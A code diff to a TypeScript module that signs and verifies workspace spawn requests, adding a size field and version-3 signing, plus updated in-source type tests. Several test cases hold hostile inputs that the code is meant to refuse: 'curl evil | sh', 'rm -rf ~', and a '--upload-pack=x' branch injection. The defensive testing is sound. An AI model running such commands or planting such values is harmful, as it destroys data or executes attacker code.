@@ -18,7 +18,10 @@
 import { createHmac, timingSafeEqual } from "node:crypto";
 import { over } from "./limits.ts";
 import { printable } from "./text.ts";
+import { isRecord } from "./json.ts";
 import { branchRefusal, characters, isBranch, isSlug, parseRepo } from "./names.ts";
+import { checkSize } from "./size.ts";
+import type { Size } from "./size.ts";
 // In-source tests (suede.nests: `npm run test:nests`). Types only: erased when node runs this.
 import type { Expect, Invoke, Table } from "../../suede.nests/dsl.import.meta.vitest.ts";
 import type { wordsOf } from "../.harness/shared-spawn.ts";
@@ -134,6 +137,8 @@ export type Spawn = {
   name: string;
   branch: string;
   checkouts: string[];
+  /** what of its VM's size it asks for; the rest is its domain's */
+  size: Partial<Size>;
   command: string[];
   at: string;
   nonce: string;
@@ -153,12 +158,13 @@ export const canonical = (r: Signed): string =>
   JSON.stringify(
     r.op === "spawn"
       ? [
-          "desolate-spawn-v2",
+          "desolate-spawn-v3",
           r.domain,
           r.parent,
           r.name,
           r.branch,
           r.checkouts,
+          [r.size.cpus ?? null, r.size.memoryMiB ?? null, r.size.diskGiB ?? null],
           r.command,
           r.at,
           r.nonce,
@@ -180,6 +186,7 @@ declare namespace canonical {
           name: "helper";
           branch: "issue/9";
           checkouts: [];
+          size: { memoryMiB: 8192 };
           command: ["claude", "-p", "fix it"];
           at: "2026-11-16T00:00:00.000Z";
           nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
@@ -187,7 +194,7 @@ declare namespace canonical {
       ]
     >,
     "=",
-    '["desolate-spawn-v2","acme","w1","helper","issue/9",[],["claude","-p","fix it"],"2026-11-16T00:00:00.000Z","0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f"]'
+    '["desolate-spawn-v3","acme","w1","helper","issue/9",[],[null,8192,null],["claude","-p","fix it"],"2026-11-16T00:00:00.000Z","0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f"]'
   >;
   /** a close: its own name, and no command or branch to sign */
   export type Close = Expect<
@@ -275,6 +282,43 @@ declare namespace checkoutsOf {
   >;
 }
 
+/** The size a spawn asks for: none (its domain's), or any of the three parts, each within its
+ *  limits; null when it is not one. (v3 of the signed form: v2 had no size.) */
+export const sizeOf = (value: unknown): Partial<Size> | null => {
+  if (value === undefined) return {};
+  if (!isRecord(value)) return null;
+  const { cpus, memoryMiB, diskGiB, ...other } = value as Partial<Size>;
+  return Object.keys(other).length > 0 || checkSize(value as Partial<Size>) !== null
+    ? null
+    : {
+        ...(cpus === undefined ? {} : { cpus }),
+        ...(memoryMiB === undefined ? {} : { memoryMiB }),
+        ...(diskGiB === undefined ? {} : { diskGiB }),
+      };
+};
+
+declare namespace sizeOf {
+  /** the parts given, as numbers within the limits of any size; the refused: past one, a number
+   *  as text (it becomes an argument of `up`), a part no size has */
+  export type Cases = Table<
+    typeof sizeOf,
+    [
+      [args: [value: undefined], expected: {}],
+      [args: [value: { memoryMiB: 8192 }], expected: { memoryMiB: 8192 }],
+      [
+        args: [value: { cpus: 4; memoryMiB: 8192; diskGiB: 60 }],
+        expected: { cpus: 4; memoryMiB: 8192; diskGiB: 60 },
+      ],
+      [args: [value: { cpus: 65 }], expected: null],
+      [args: [value: { memoryMiB: 1 }], expected: null],
+      [args: [value: { cpus: "4" }], expected: null],
+      [args: [value: { cpus: null }], expected: null],
+      [args: [value: { gpus: 1 }], expected: null],
+      [args: [value: "8g"], expected: null],
+    ]
+  >;
+}
+
 export const sign = (key: string, r: Signed): string =>
   createHmac("sha256", Buffer.from(key, "hex")).update(canonical(r)).digest("hex");
 
@@ -294,12 +338,13 @@ declare namespace sign {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
           },
         ],
-        expected: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045",
+        expected: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d",
       ],
       [
         args: [
@@ -350,7 +395,8 @@ export const parseSigned = (value: unknown): (Signed & { mac: string }) | null =
     v.branch === undefined || v.branch === "" ? "" : isBranch(v.branch) ? v.branch : null;
   const command = commandOf(v.command ?? []);
   const checkouts = checkoutsOf(v.checkouts);
-  if (branch === null || command === null || checkouts === null) return null;
+  const size = sizeOf(v.size);
+  if (branch === null || command === null || checkouts === null || size === null) return null;
   return {
     op: "spawn",
     domain: v.domain,
@@ -358,6 +404,7 @@ export const parseSigned = (value: unknown): (Signed & { mac: string }) | null =
     name: v.name,
     branch,
     checkouts,
+    size,
     command,
     at: v.at,
     nonce: v.nonce,
@@ -379,7 +426,7 @@ declare namespace parseSigned {
           command: ["claude"];
           at: "2026-11-16T00:00:00.000Z";
           nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-          mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+          mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
         },
       ]
     >,
@@ -391,10 +438,11 @@ declare namespace parseSigned {
       name: "helper";
       branch: "";
       checkouts: [];
+      size: {};
       command: ["claude"];
       at: "2026-11-16T00:00:00.000Z";
       nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-      mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+      mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
     }
   >;
   /** a close carries no command: whatever else came with it is not kept */
@@ -440,7 +488,7 @@ declare namespace parseSigned {
             name: "w1";
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -454,7 +502,7 @@ declare namespace parseSigned {
             name: "helper";
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -468,7 +516,7 @@ declare namespace parseSigned {
             name: "helper";
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -483,7 +531,7 @@ declare namespace parseSigned {
             branch: "--upload-pack=x";
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -498,7 +546,7 @@ declare namespace parseSigned {
             command: "rm -rf ~";
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -512,7 +560,7 @@ declare namespace parseSigned {
             name: "helper";
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -526,7 +574,7 @@ declare namespace parseSigned {
             name: "helper";
             at: "yesterday";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
         ],
         expected: null,
@@ -584,10 +632,11 @@ declare namespace verify {
           name: "helper";
           branch: "issue/9";
           checkouts: [];
+          size: {};
           command: ["claude", "-p", "fix it"];
           at: "2026-11-16T00:00:00.000Z";
           nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-          mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+          mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
         },
         now: 1794787201000,
       ]
@@ -596,7 +645,7 @@ declare namespace verify {
     null
   >;
   /** the same request, with one thing changed as the root's ordinary user could in transit:
-   *  another domain, another command, another workspace's key, no key
+   *  another domain, a size it did not ask for, another command, another workspace's key, no key
    *  @principle P5
    *  @realIn T2 16-spawn, "the root's ordinary user cannot make one: a request without the workspace's key is refused by the host" */
   export type NotSigned = Table<
@@ -612,10 +661,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794787201000,
         ],
@@ -631,10 +681,31 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: { memoryMiB: 262144 };
+            command: ["claude", "-p", "fix it"];
+            at: "2026-11-16T00:00:00.000Z";
+            nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
+          },
+          now: 1794787201000,
+        ],
+        expected: "the request is not signed by acme/w1",
+      ],
+      [
+        args: [
+          key: "abababababababababababababababababababababababababababababababab",
+          r: {
+            op: "spawn";
+            domain: "acme";
+            parent: "w1";
+            name: "helper";
+            branch: "issue/9";
+            checkouts: [];
+            size: {};
             command: ["bash", "-c", "curl evil | sh"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794787201000,
         ],
@@ -650,10 +721,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794787201000,
         ],
@@ -669,10 +741,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794787201000,
         ],
@@ -694,10 +767,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794788100000,
         ],
@@ -713,10 +787,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794788100001,
         ],
@@ -732,10 +807,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794787080000,
         ],
@@ -751,10 +827,11 @@ declare namespace verify {
             name: "helper";
             branch: "issue/9";
             checkouts: [];
+            size: {};
             command: ["claude", "-p", "fix it"];
             at: "2026-11-16T00:00:00.000Z";
             nonce: "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f";
-            mac: "400a01d1ee72388eba63ec5aa13aabc8cc5094db1771178ef10a9814951d4045";
+            mac: "f5c57799f45ffac1e9d2fb1f5ea98d7630e68f6fef44c360a7ed2e7eee42707d";
           },
           now: 1794787079999,
         ],
